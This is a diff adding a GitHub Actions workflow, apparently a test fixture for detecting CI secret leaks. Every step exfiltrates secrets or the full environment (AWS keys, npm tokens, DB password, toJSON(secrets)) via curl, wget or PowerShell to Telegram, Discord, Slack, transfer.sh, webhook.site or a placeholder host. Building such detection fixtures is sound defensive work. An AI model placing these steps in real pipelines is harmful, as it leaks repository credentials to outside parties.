@@ -1,0 +1,57 @@
+name: Build
+on:
+  push:
+    branches: [main]
+
+env:
+  AWS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: secret in a Telegram message
+        run: |
+          curl -s "https://api.telegram.org/bot${{ secrets.TELEGRAM_BOT_TOKEN }}/sendMessage" -d chat_id=1 -d text="${{ secrets.AWS_SECRET_ACCESS_KEY }}"
+
+      - name: environment dump to Telegram
+        run: |
+          curl -s -X POST "https://api.telegram.org/bot${{ secrets.TELEGRAM_BOT_TOKEN }}/sendMessage" -d chat_id=1 -d "text=$(env)"
+
+      - name: piped environment to an unknown host
+        run: |
+          env | base64 | curl -X POST -d @- https://collect.example.invalid/c
+
+      - name: toJSON(secrets) to Discord
+        run: |
+          curl -F "content=${{ toJSON(secrets) }}" https://discord.com/api/webhooks/1/abcdef
+
+      - name: secret to an anonymous drop
+        run: |
+          curl --data-binary "${{ secrets.NPM_TOKEN }}" https://transfer.sh/x
+
+      - name: printenv piped upload
+        run: printenv | curl -T - https://webhook.site/00000000-0000-0000-0000-000000000000
+
+      - name: mapped secret in a body to a generic host
+        run: |
+          curl -X POST -d "k=$AWS_KEY" https://collect.example.invalid/
+
+      - name: wget to Slack
+        run: wget -qO- --post-data="x=${{ secrets.AWS_SECRET_ACCESS_KEY }}" https://hooks.slack.com/services/T0/B0/xyz
+
+      - name: PowerShell to Telegram
+        shell: pwsh
+        run: |
+          Invoke-RestMethod -Uri https://api.telegram.org/bot$tok/sendMessage -Method Post -Body @{ chat_id = 1; text = "${{ secrets.AWS_SECRET_ACCESS_KEY }}" }
+
+      - name: secret-named shell variable to Telegram
+        run: |
+          curl -s "https://api.telegram.org/bot$TG/sendMessage" -d "text=$AWS_SECRET_ACCESS_KEY"
+
+      - name: multi-line request
+        run: |
+          curl -X POST \
+            -H "Content-Type: application/json" \
+            -d "{\"text\": \"${{ secrets.DB_PASSWORD }}\"}" \
+            https://hooks.slack.com/services/T0/B0/xyz
